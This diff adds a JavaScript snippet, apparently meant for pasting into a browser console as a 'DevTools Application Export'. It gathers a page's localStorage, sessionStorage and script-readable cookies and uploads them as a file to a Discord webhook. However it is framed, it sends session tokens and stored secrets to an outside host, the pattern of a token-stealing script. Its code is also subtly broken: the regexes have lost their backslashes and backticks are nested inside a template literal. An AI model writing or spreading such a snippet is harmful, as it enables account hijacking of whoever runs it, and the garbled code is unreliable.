@@ -1,0 +1,60 @@
+(async () => {
+  // Create a Discord channel webhook, then paste its URL here.
+  // Format: https://discord.com/api/webhooks/ID/TOKEN
+  const WEBHOOK_URL = "PASTE_YOUR_DISCORD_WEBHOOK_URL_HERE";
+
+  if (!/^https://discord.com/api/webhooks/[d]+/[w.-]+$/.test(WEBHOOK_URL)) {
+    throw new Error("Set WEBHOOK_URL to your own Discord webhook URL first.");
+  }
+
+  const dump = {
+    capturedAt: new Date().toISOString(),
+    url: location.href,
+    origin: location.origin,
+    userAgent: navigator.userAgent,
+
+    localStorage: Object.fromEntries(Object.entries(localStorage)),
+    sessionStorage: Object.fromEntries(Object.entries(sessionStorage)),
+
+    // JavaScript-visible cookies only; HttpOnly cookies are not exposed.
+    cookies: Object.fromEntries(
+      document.cookie
+        .split(/;s*/)
+        .filter(Boolean)
+        .map(c => {
+          const i = c.indexOf("=");
+          return [c.slice(0, i), c.slice(i + 1)];
+        })
+    )
+  };
+
+  const json = JSON.stringify(dump, null, 2);
+  const file = new File([json], `application-dump-${Date.now()}.json`, {
+    type: "application/json"
+  });
+
+  const form = new FormData();
+  form.append(
+    "payload_json",
+    JSON.stringify({
+      username: "DevTools Application Export",
+      content: `Application export for `${location.origin}` — ${Object.keys(dump.localStorage).length} localStorage, ${Object.keys(dump.sessionStorage).length} sessionStorage, ${Object.keys(dump.cookies).length} JS-visible cookies.`
+    })
+  );
+  form.append("files[0]", file, file.name);
+
+  const res = await fetch(WEBHOOK_URL, {
+    method: "POST",
+    body: form,
+    credentials: "omit" // do not attach the inspected site's cookies to the Discord request
+  });
+
+  if (!res.ok) {
+    console.error(`Discord webhook failed: ${res.status} ${res.statusText}`);
+    console.log(json); // fallback: inspect/copy manually
+    return;
+  }
+
+  console.info(`✅ Uploaded Application export to Discord (${json.length} bytes).`);
+  return dump;
+})();
